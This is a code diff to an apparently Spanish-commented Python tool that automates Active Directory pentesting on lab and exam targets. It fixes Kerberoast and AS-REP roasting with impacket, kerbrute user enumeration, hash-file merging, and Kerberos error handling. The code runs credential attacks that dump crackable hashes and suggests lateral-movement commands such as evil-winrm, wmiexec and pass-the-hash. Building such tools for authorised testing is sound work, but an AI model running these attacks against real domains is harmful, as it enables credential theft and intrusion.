@@ -3011,6 +3011,24 @@ def base_domain(d):
     return ".".join(parts[-2:]) if len(parts) >= 2 else d
 
 
+def _resolve_early_ad_domain(extra_dom, early_domains):
+    """Dominio AD para la Fase 5d (Kerberoast/AS-REP con GetUserSPNs/GetNPUsers, 'certipy find
+    -u user@dominio') ANTES de que main() calcule los dominios "oficiales" (crt.sh/--vhost-names,
+    más abajo en el mismo run). `extra_dom` (-D/--domain o --vhost, o si no se dio ninguno el
+    FQDN del objetivo — ver _reconcile_domain) tiene PRIORIDAD sobre `early_domains`
+    (discover_domains, vía _DOM_RE): ese regex solo reconoce TLD de laboratorio (htb/local/lan/
+    thm/box/vl/corp/internal), así que un dominio real de examen (p. ej. 'medtech.com',
+    'oscp.exam'), aunque se diera explícitamente con -D o como FQDN del objetivo
+    ('dc01.medtech.com'), NUNCA entraba en `early_domains` y el cálculo caía al NetBIOS corto
+    (GetUserSPNs/GetNPUsers 'MEDTECH/user:pass' → baseDN roto, LDAP falla en silencio; #G4).
+    base_domain() reduce `extra_dom` al dominio registrable (igual que ya hace para
+    extra_domain en el resto de fases), así que tanto '-D medtech.com' como el FQDN completo del
+    objetivo dan el mismo resultado. None si no hay ni `extra_dom` ni ningún apex de laboratorio
+    en `early_domains` (sin AD conocido todavía). Puro → testeable sin red."""
+    return (base_domain(extra_dom) if extra_dom else None) or next(
+        (d for d in early_domains if base_domain(d) == d), None)
+
+
 # Zonas DNS / naming-contexts que Active Directory crea solo: DomainDnsZones y ForestDnsZones
 # (particiones de aplicación DNS), _msdcs (zona de localización de servicios) y los NC LDAP
 # Configuration/Schema. Al enumerar DNS/LDAP aparecen como FQDN (p. ej. 'DomainDnsZones.corp.local')
@@ -3634,6 +3652,18 @@ def _userenum_wordlist(arg=None):
     return None
 
 
+def _userenum_wordlist_missing_warning(arg):
+    """Mensaje de aviso si `--userenum-wordlist` apunta a una ruta que NO existe, o None si está
+    bien (o si no se pasó). Antes `_userenum_wordlist(arg)` devolvía None en silencio con una
+    ruta inexistente — se caía al modo automático (jsmith.txt/shortlist) sin avisar, y el
+    operador creía que su wordlist grande se estaba usando cuando en realidad corrió la
+    automática pequeña. Puro → testeable sin red."""
+    if arg and not Path(arg).is_file():
+        return (f"--userenum-wordlist {arg}: la ruta no existe o no es un fichero — se ignora y "
+                "cae al modo automático (jsmith.txt/shortlist); corrige la ruta si quieres usar esa lista")
+    return None
+
+
 def _awesome_mix_wordlist():
     """awesome-mix-vol1.txt si está instalada (ver _AWESOME_MIX_USERLISTS), si no None — la
     misma lógica de instalación opcional que _userenum_wordlist pero SOLO se consulta como
@@ -3812,6 +3842,24 @@ def _rdp_credssp_indeterminate(np, out):
 # por Kerberos, así que --local-auth queda fuera — lo filtra el llamante, no esta función).
 _NTLM_NOT_SUPPORTED_RE = re.compile(r"STATUS_NOT_SUPPORTED", re.I)
 _NTLM_RESTRICTED_PROTOS = ("smb", "ldap", "winrm", "mssql")
+
+
+_KRB_NONCRED_ERR_RE = re.compile(
+    r"KDC_ERR_WRONG_REALM|S_PRINCIPAL_UNKNOWN|ETYPE_NOSUPP|KEY_EXPIRED|Name or service not known|"
+    r"Temporary failure in name resolution|timed out|Connection refused|Cannot find KDC", re.I)
+
+
+def _krb_reject_verdict(out):
+    """Cola del hallazgo cuando el reintento '-k' TAMBIÉN falló sin ser clock skew. Solo afirma
+    'credencial probablemente incorrecta' si la salida no trae un error de KDC/red que NO es de
+    credencial (WRONG_REALM, S_PRINCIPAL_UNKNOWN, ETYPE_NOSUPP con RC4 desactivado, KEY_EXPIRED =
+    válida pero caducada, FQDN sin resolver, timeout) ni viene vacía. Puro → testeable sin red."""
+    if not (out or "").strip() or _KRB_NONCRED_ERR_RE.search(out):
+        return ("NO CONCLUYENTE: el fallo de '-k' puede NO ser de credencial (error de KDC/realm/SPN/"
+                "cifrado, contraseña caducada, FQDN sin resolver o timeout) — revisa la salida de nxc -k "
+                "antes de descartarla o darla por válida.")
+    return ("usuario/contraseña probablemente incorrectos (o cuenta deshabilitada/bloqueada); "
+            "verifícala a mano antes de descartarla del todo.")
 
 
 def _ntlm_restricted_indeterminate(np, out):
@@ -11591,6 +11639,27 @@ def _merge_write_ad_users(base, users):
     return merged
 
 
+def _merge_write_asrep_hashes(base, hashes):
+    """Escribe <base>/asrep_kerbrute.txt MEZCLANDO con lo que ya hubiera, en vez de pisarlo
+    entero — mismo bug que _merge_write_ad_users, pero con los hashes $krb5asrep$ que kerbrute
+    userenum vuelca. `_kerbrute_userenum` encadena VARIOS pases (shortlist, jsmith.txt,
+    awesome-mix…) y cada uno puede dar con cuentas sin pre-auth DISTINTAS: con `write_text` a
+    secas, el pase 2 sustituía el fichero entero y el hash que el pase 1 ya había volcado se
+    perdía, aunque el hallazgo ('N hash(es) AS-REP ya volcados') del pase 1 siguiera señalando a
+    ese mismo fichero. Dedup EXACTO (no case-insensitive: el hash en sí es sensible a mayúsculas/
+    minúsculas, a diferencia de un nombre de usuario), orden estable. Nunca lanza."""
+    path = Path(base) / "asrep_kerbrute.txt"
+    existing = []
+    if path.is_file():
+        try:
+            existing = [l.strip() for l in path.read_text(encoding="utf-8", errors="replace").splitlines() if l.strip()]
+        except OSError as _swallowed:
+            _dbg('asrep_kerbrute.txt previo ilegible — se sobrescribe', _swallowed)
+    merged = list(dict.fromkeys(existing + list(hashes)))
+    path.write_text("\n".join(merged) + "\n", encoding="utf-8")
+    return merged
+
+
 def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
     """Un pase de `kerbrute userenum` con la wordlist `wl` YA resuelta: lo ejecuta, parsea
     usuarios/cuentas sin pre-auth/hashes AS-REP/cobertura, y anota todo en `res` (steps +
@@ -11612,16 +11681,35 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
         except OSError:
             pass
     users, noauth = _parse_kerbrute_users(out)
+    # kerbrute (ropnop, session/errors.go) aborta con "...Aborting..." por bloqueo ("USER LOCKED
+    # OUT and safe mode on!"), red ("NETWORK ERROR - Can't talk to KDC.") o realm equivocado
+    # ("...Wrong Realm..."), SIN tocar rc (sale 0, no None) ni la línea 'Done! Tested N (0 valid)'
+    # — _spray_phase ya distingue esto (ver ahí), pero _kerbrute_run_pass no: un abort se parseaba
+    # como un enum LIMPIO que de verdad no encontró usuarios ("0 válido(s)"), indistinguible de un
+    # pase que de verdad probó la lista entera y no acertó ninguno.
+    _kb_abort = re.search(r"aborting", out or "", re.I)
+    _kb_abort_why = (
+        "bloqueo de cuentas detectado (USER LOCKED OUT)" if re.search(r"LOCKED OUT|safe mode", out or "", re.I)
+        else "red/KDC inalcanzable" if re.search(r"Can't talk to KDC|NETWORK ERROR", out or "", re.I)
+        else "realm/dominio equivocado (Wrong Realm)" if re.search(r"Wrong Realm", out or "", re.I)
+        else "causa desconocida") if _kb_abort else None
     # run_capture devuelve rc=None cuando saltó el timeout (sobre un túnel lento jsmith.txt o una
     # --userenum-wordlist grande pueden superarlo): la salida es PARCIAL. Antes se parseaba y se
     # reportaba como una enumeración COMPLETA, y el operador no sabía que debía relanzarla — justo
-    # la clase de "parcial presentado como completo" que marcó sobre el túnel.
-    partial = rc is None
-    psfx = (f" (PARCIAL — kerbrute superó el timeout de {kb_timeout}s; relánzalo a mano con "
-            "--userenum-wordlist para la lista completa)" if partial else "")
+    # la clase de "parcial presentado como completo" que marcó sobre el túnel. Un abort cuenta
+    # también como PARCIAL (ver arriba).
+    partial = rc is None or bool(_kb_abort)
+    if rc is None:
+        psfx = (f" (PARCIAL — kerbrute superó el timeout de {kb_timeout}s; relánzalo a mano con "
+                "--userenum-wordlist para la lista completa)")
+    elif _kb_abort:
+        psfx = f" (PARCIAL — kerbrute ABORTÓ: {_kb_abort_why}; el pase NO se completó, relánzalo tras resolverlo)"
+    else:
+        psfx = ""
     _step(res, f"kerbrute userenum -d {domain} --dc {ip} {wl}", bool(users) and not partial, out,
           note="enum de usuarios AD por Kerberos pre-auth (solo lectura, no bloquea cuentas)"
-               + (" — CORTADO por timeout: lista PARCIAL" if partial else ""))
+               + (" — CORTADO por timeout: lista PARCIAL" if rc is None
+                  else f" — ABORTADO por kerbrute ({_kb_abort_why}): lista PARCIAL" if _kb_abort else ""))
     if users:
         _kbu_f = (f"Kerberos: {len(users)} usuario(s) AD válidos por kerbrute ({Path(wl).name})"
                                 + (f" (→ {base / 'ad_users.txt'})" if base else "") + ": "
@@ -11655,7 +11743,7 @@ def _kerbrute_run_pass(res, kb, ip, domain, wl, base):
         _hf = "asrep_kerbrute.txt"
         if base:
             try:
-                (base / _hf).write_text("\n".join(hashes) + "\n", encoding="utf-8")
+                _merge_write_asrep_hashes(base, hashes)
             except OSError as _swallowed:
                 warn(f"no pude guardar el fichero de hashes: {_swallowed}")
         res["findings"].append(("alta", f"Kerberos: {len(hashes)} hash(es) AS-REP ya volcados por kerbrute"
@@ -16242,6 +16330,21 @@ def _count_roast(out):
     return len(re.findall(r"\$krb5(?:asrep|tgs)\$", out or ""))
 
 
+def _count_roast_file(path):
+    """Como _count_roast, pero leyendo el FICHERO de '-outputfile' en vez de stdout — GetUserSPNs/
+    GetNPUsers (impacket 0.13.1, GetUserSPNs.py: 'if fd is None: print(entry) else:
+    fd.write(entry)') con '-outputfile' vuelca los hashes SOLO al fichero, nunca a stdout; stdout
+    con outputfile trae solo la tabla de SPN (Kerberoast) o nada (AS-REP). Antes se contaba con
+    _count_roast(out) sobre el stdout capturado: con '-outputfile' siempre daba 0, el paso se
+    marcaba como fallido y no salía ningún hallazgo aunque el fichero sí tuviera hashes de verdad
+    (#G1). 0 si el fichero no existe o no se pudo leer (p. ej. el comando falló antes de escribir
+    nada, o nunca llegó a correr)."""
+    try:
+        return _count_roast(Path(path).read_text(encoding="utf-8", errors="replace"))
+    except OSError:
+        return 0
+
+
 # GetUserSPNs/GetNPUsers (y cualquier auth Kerberos) rechazan el ticket con KRB_AP_ERR_SKEW si el
 # reloj LOCAL (el de quien corre palantir) y el del DC difieren más de ~5 min (MaxClockSkew por
 # defecto) — pasa ANTES de comprobar nada de la credencial/ataque, así que "0 hashes" aquí NO
@@ -17910,28 +18013,50 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # AS-REP). Fichero renombrado de 'kerb_nxc.txt' a 'kerb.txt' — ya no lo escribe nxc.
     getuserspns = _impacket_suggest_bin("GetUserSPNs")
     kerb_outfile = str(base / "kerb.txt") if base else "kerb.txt"
+    # _impacket_suggest_bin cae a 'GetUserSPNs.py' si no encuentra ni 'impacket-GetUserSPNs' ni
+    # 'GetUserSPNs' en el PATH — y ese nombre de fallback casi nunca existe de verdad. Sin este
+    # chequeo, run_capture devuelve rc=None por FileNotFoundError (igual que un timeout real) y
+    # el paso se marcaba "CORTADO por timeout" cuando en realidad impacket no está instalado.
+    _getuserspns_have = have(getuserspns)
     if domain:
         # use_krb (NTLM restringido en el DC, ver _kerberos_fallback): sin '-k' aquí, GetUserSPNs
         # negocia NTLM por defecto y falla con 'NTLM negotiation failed' — n=0, SIN tocar la
         # rama de skew, así que se reportaba en silencio como "sin SPNs" (falso negativo real,
         # visto en vivo contra HTB Voleur). Con '-k', GetUserSPNs pide su propio TGT con la
         # MISMA contraseña (igual que nxc/-k), sin depender de un 'kinit' aparte.
-        k_auth = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
+        # '-k' SIN '-dc-host' (DC con NTLM restringido): impacket resuelve el nombre del DC con
+        # SMBConnection.login('', '') (utils.py: init_ldap_session/_get_machine_name) — con NTLM
+        # desactivado esa sesión nula falla con 'NTLM is disabled. Try to specify ... -dc-host',
+        # GetUserSPNs no llega ni a autenticar y n=0 se reporta como "sin SPNs" en silencio.
+        # dc_host (FQDN del DC, ya resuelto por el llamante — ver _creds_enum/certipy arriba)
+        # evita esa resolución. Mismo patrón que certipy ('-target dc_host', más abajo).
+        k_auth = ((["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else [])
+                  + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         k_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
-        rc, out = _run_capture_retry(
-            [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile],
-            timeout=90, quiet=True)
-        n = _count_roast(out)
+        _k_cmd = [getuserspns, k_ident] + k_auth + ["-request", "-dc-ip", ip, "-outputfile", kerb_outfile]
+        rc, out = _run_capture_retry(_k_cmd, timeout=90, quiet=True)
+        n = _count_roast_file(kerb_outfile)
+        # Reloj desviado (KRB_AP_ERR_SKEW): se re-sincroniza con el helper de siempre y se repite UNA
+        # vez (igual que certipy/_kerberos_fallback); con --resume/--no-footprint nadie lo había hecho.
+        if n == 0 and _KRB_SKEW_RE.search(out or "") and _try_clock_sync(res, ip):
+            rc, out = _run_capture_retry(_k_cmd, timeout=90, quiet=True)
+            n = _count_roast_file(kerb_outfile)
+        if not _getuserspns_have:
+            res["missing"].append(f"{getuserspns} (impacket-scripts / pip install impacket)")
         # rc=None = timeout con salida PARCIAL (sobre el túnel): _count_roast subcuenta y se
         # reportaba como completo. Se marca para que el operador sepa que debe relanzarlo (#55).
-        _kpart = " (POSIBLEMENTE INCOMPLETO — GetUserSPNs superó el timeout de 90s; relánzalo a mano)" if rc is None else ""
+        # Si el binario no está instalado, rc TAMBIÉN sale None (FileNotFoundError) — no es un
+        # timeout, así que no se anota como tal (ver _getuserspns_have arriba).
+        _kpart = " (POSIBLEMENTE INCOMPLETO — GetUserSPNs superó el timeout de 90s; relánzalo a mano)" if (rc is None and _getuserspns_have) else ""
         k_shown = (f"{getuserspns} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
                    + ("-hashes *** " if is_hash else "")
-                   + ("-k " if use_krb else "")
+                   + ("-k -dc-host " + dc_host + " " if (use_krb and dc_host) else ("-k " if use_krb else ""))
                    + f"-request -dc-ip {ip} -outputfile {kerb_outfile}")
         _step(res, k_shown, n > 0 and rc is not None, mask(out),
               note="Kerberoast (cuentas con SPN): TGS para TODAS las cuentas con SPN del dominio — "
-                   "vuelca hashes crackeables con hashcat/john" + (" — CORTADO por timeout" if rc is None else ""))
+                   "vuelca hashes crackeables con hashcat/john"
+                   + (" — CORTADO por timeout" if (rc is None and _getuserspns_have) else "")
+                   + ("" if _getuserspns_have else " — impacket (GetUserSPNs) no está instalado"))
         if n:
             res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de Kerberoast (cuentas con SPN) → {kerb_outfile} (crackear con hashcat){_kpart}"))
         elif _KRB_SKEW_RE.search(out or ""):
@@ -17956,22 +18081,33 @@ def _creds_enum_ldap(res, nxc, ip, u, secret, is_hash, is_dc, dc_host, seen, dom
     # escribe nxc, así que el sufijo quedaba mal puesto.
     getnpusers = _impacket_suggest_bin("GetNPUsers")
     asrep_outfile = str(base / "asrep.txt") if base else "asrep.txt"
+    # Mismo chequeo que _getuserspns_have arriba: sin él, impacket no instalado se confundía
+    # con un timeout real ('CORTADO por timeout').
+    _getnpusers_have = have(getnpusers)
     if domain:
-        # Mismo arreglo (y mismo falso negativo real, visto en vivo) que GetUserSPNs arriba.
-        g_auth = (["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else []) + (["-k"] if use_krb else [])
+        # Mismo arreglo (y mismo falso negativo real, visto en vivo) que GetUserSPNs arriba:
+        # '-k' sin '-dc-host' falla contra un DC con NTLM desactivado (ver comentario arriba).
+        g_auth = ((["-hashes", f"{_LM_HASH_EMPTY}:{secret}"] if is_hash else [])
+                  + (["-k", "-dc-host", dc_host] if (use_krb and dc_host) else (["-k"] if use_krb else [])))
         g_ident = f"{domain}/{u}:{'' if is_hash else (secret or '')}"
-        rc, out = _run_capture_retry(
-            [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile],
-            timeout=90, quiet=True)
-        n = _count_roast(out)
-        _gpart = " (POSIBLEMENTE INCOMPLETO — GetNPUsers superó el timeout de 90s; relánzalo a mano)" if rc is None else ""
+        _g_cmd = [getnpusers, g_ident] + g_auth + ["-request", "-dc-ip", ip, "-outputfile", asrep_outfile]
+        rc, out = _run_capture_retry(_g_cmd, timeout=90, quiet=True)
+        n = _count_roast_file(asrep_outfile)
+        if n == 0 and _KRB_SKEW_RE.search(out or "") and _try_clock_sync(res, ip):
+            rc, out = _run_capture_retry(_g_cmd, timeout=90, quiet=True)
+            n = _count_roast_file(asrep_outfile)
+        if not _getnpusers_have:
+            res["missing"].append(f"{getnpusers} (impacket-scripts / pip install impacket)")
+        _gpart = " (POSIBLEMENTE INCOMPLETO — GetNPUsers superó el timeout de 90s; relánzalo a mano)" if (rc is None and _getnpusers_have) else ""
         g_shown = (f"{getnpusers} {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)} "
                    + ("-hashes *** " if is_hash else "")
-                   + ("-k " if use_krb else "")
+                   + ("-k -dc-host " + dc_host + " " if (use_krb and dc_host) else ("-k " if use_krb else ""))
                    + f"-request -dc-ip {ip} -outputfile {asrep_outfile}")
         _step(res, g_shown, n > 0 and rc is not None, mask(out),
               note="AS-REP (cuentas sin preauth): consulta LDAP directa por TODAS las roasteables del "
-                   "dominio (no depende de wordlist) — vuelca hashes crackeables con hashcat/john" + (" — CORTADO por timeout" if rc is None else ""))
+                   "dominio (no depende de wordlist) — vuelca hashes crackeables con hashcat/john"
+                   + (" — CORTADO por timeout" if (rc is None and _getnpusers_have) else "")
+                   + ("" if _getnpusers_have else " — impacket (GetNPUsers) no está instalado"))
         if n:
             res["findings"].append(("alta", f"LDAP (cred {u}): {n} hash(es) de AS-REP (cuentas sin preauth) → {asrep_outfile} (crackear con hashcat){_gpart}"))
         elif _KRB_SKEW_RE.search(out or ""):
@@ -19464,8 +19600,7 @@ def _reuse_chain(ip, buckets, proto_meta, res_by_proto, cred_pool, tried, enrich
                         res["findings"].append(("media",
                             f"{np.upper()}: nxc rechazó la credencial reutilizada «{cred_disp}» con STATUS_NOT_SUPPORTED, "
                             "y el reintento automático por Kerberos (krb5.conf propio + '-k') TAMBIÉN la rechazó — ya "
-                            "no es solo NTLM restringido: usuario/contraseña probablemente incorrectos (o cuenta "
-                            "deshabilitada/bloqueada); verifícala a mano antes de descartarla del todo."))
+                            "no es solo NTLM restringido: " + _krb_reject_verdict(_krb_out)))
                     else:
                         res["findings"].append(("media",
                             f"{np.upper()}: nxc rechazó la credencial reutilizada «{cred_disp}» con STATUS_NOT_SUPPORTED — "
@@ -19880,8 +20015,7 @@ def provided_creds_check(ip, services, creds, bulk=None, local_auth=False, is_ha
                     res["findings"].append(("media",
                         f"{np.upper()}: nxc rechazó la credencial aportada «{masked}» con STATUS_NOT_SUPPORTED, y "
                         "el reintento automático por Kerberos (krb5.conf propio + '-k') TAMBIÉN la rechazó — ya "
-                        "no es solo NTLM restringido: usuario/contraseña probablemente incorrectos (o cuenta "
-                        "deshabilitada/bloqueada); verifícala a mano antes de descartarla del todo."))
+                        "no es solo NTLM restringido: " + _krb_reject_verdict(_krb_out)))
                 else:
                     res["findings"].append(("media",
                         f"{np.upper()}: nxc rechazó la credencial aportada «{masked}» con STATUS_NOT_SUPPORTED — "
@@ -23529,6 +23663,34 @@ def _fill_netbios_placeholder(footprints, name):
         _map_cmds(fpr, lambda n: n.replace("NETBIOS-DEL-DC", name))
 
 
+# fp_ldap, _smb_ad_enum y fp_kerberos dejan, en el footprint ANÓNIMO (antes de que exista
+# ninguna credencial), un next-step GENÉRICO de roasting con el placeholder 'DOMINIO/USER:PASS
+# -request ...': el MISMO ataque, pero con tres comentarios finales DISTINTOS según de dónde
+# salga (bug #M9 de la auditoría: antes solo se filtraban los dos de fp_ldap — "con creds" —, y
+# las variantes "con credenciales válidas"/"con credenciales válidas" de _smb_ad_enum/
+# fp_kerberos sobrevivían a _fill_cred_placeholder y se rellenaban SIN '-k', el mismo comando
+# roto que todo este bloque existe para evitar).
+_REDUNDANT_ROAST_SUFFIXES = (
+    "   # AS-REP roast (con creds): cuentas sin preauth → hash crackeable",
+    "   # Kerberoast (con creds): cuentas con SPN → hash crackeable",
+    # variantes de _smb_ad_enum y fp_kerberos: mismo comando sin '-k', mismo problema
+    "   # AS-REP roast (con credenciales válidas)",
+    "   # Kerberoast (con credenciales válidas)",
+    "   # Kerberoasting (con credenciales válidas)")
+
+
+def _strip_redundant_roast_suggestions(footprints):
+    """Quita, de TODOS los next-steps de TODOS los `footprints`, los que terminan en alguno de
+    _REDUNDANT_ROAST_SUFFIXES — ver ahí. Se llama SOLO cuando ya hay una credencial real
+    confirmada (ver _fill_cred_placeholder, mismo punto del run): _creds_enum YA ejecutó el
+    roasting de verdad con esa credencial (con '-k' cuando hizo falta) nada más validarla, así
+    que el placeholder genérico, rellenado a ciegas y SIN '-k', queda redundante en el mejor
+    caso y roto en el peor (DC con NTLM restringido). Muta `footprints` in-place. Puro en el
+    sentido de "sin red/IO" → testeable sin red."""
+    for fpr in footprints:
+        fpr["next"] = [n for n in fpr["next"] if not n.endswith(_REDUNDANT_ROAST_SUFFIXES)]
+
+
 def _fill_cred_placeholder(footprints):
     """Varios next-steps ('evil-winrm -i ip -u USER -p PASS', 'impacket-wmiexec
     DOMINIO/USER:PASS@ip', 'nxc smb ip -u USER -p PASS -x whoami', 'xfreerdp ... /u:USER
@@ -23594,11 +23756,7 @@ def _fill_cred_placeholder(footprints):
         # SOLO por Kerberos, el GetNPUsers/GetUserSPNs resultante sin '-k' en el informe). Se
         # quitan (no se rellenan) en cuanto hay una credencial real: lo que ya se intentó solo no
         # necesita además un next-step manual, roto o no.
-        _REDUNDANT_ROAST_SUFFIXES = (
-            "   # AS-REP roast (con creds): cuentas sin preauth → hash crackeable",
-            "   # Kerberoast (con creds): cuentas con SPN → hash crackeable")
-        for fpr in footprints:
-            fpr["next"] = [n for n in fpr["next"] if not n.endswith(_REDUNDANT_ROAST_SUFFIXES)]
+        _strip_redundant_roast_suggestions(footprints)
     # Pass-the-hash: plantillas APARTE ('-u USER -H HASH'/'/u:USER /pth:HASH'/'-hashes :HASH
     # ...USER@'), nunca las mismas que la contraseña (cada herramienta usa un flag DISTINTO para
     # hash, no solo un valor distinto en el mismo flag — ver _stash_valid_cred). 'DOMINIO' (si lo
@@ -24305,7 +24463,7 @@ def run_one(ip, name, args, folder=None):
                 _early_domains = discover_domains(services, host)
                 if name and name not in _early_domains:
                     _early_domains = sorted(set(_early_domains) | {name})
-                _early_ad_domain = next((d for d in _early_domains if base_domain(d) == d), None)
+                _early_ad_domain = _resolve_early_ad_domain(extra_dom, _early_domains)
                 # FQDN del objetivo ('netbios.dominio'), para que el looteo real de smbclient (ver
                 # _loot_share/provided_creds_check) y 'certipy find -k' construyan el SPN correcto
                 # por Kerberos — operator-reported en vivo (HTB Voleur: smbclient con la IP como
@@ -25279,6 +25437,9 @@ def main():
               "contenido de los ficheros. Usa --no-loot si quieres el spider de contenido de nxc.",
               file=sys.stderr)
     USERENUM_WORDLIST = args.userenum_wordlist
+    _uw_msg = _userenum_wordlist_missing_warning(USERENUM_WORDLIST)
+    if _uw_msg:
+        warn(_uw_msg)
     NO_USERENUM = args.no_userenum
     SPRAY_PASSWORDS = [p for p in (args.spray.split(",") if args.spray else []) if p] or None
     if args.snmp_wordlist:
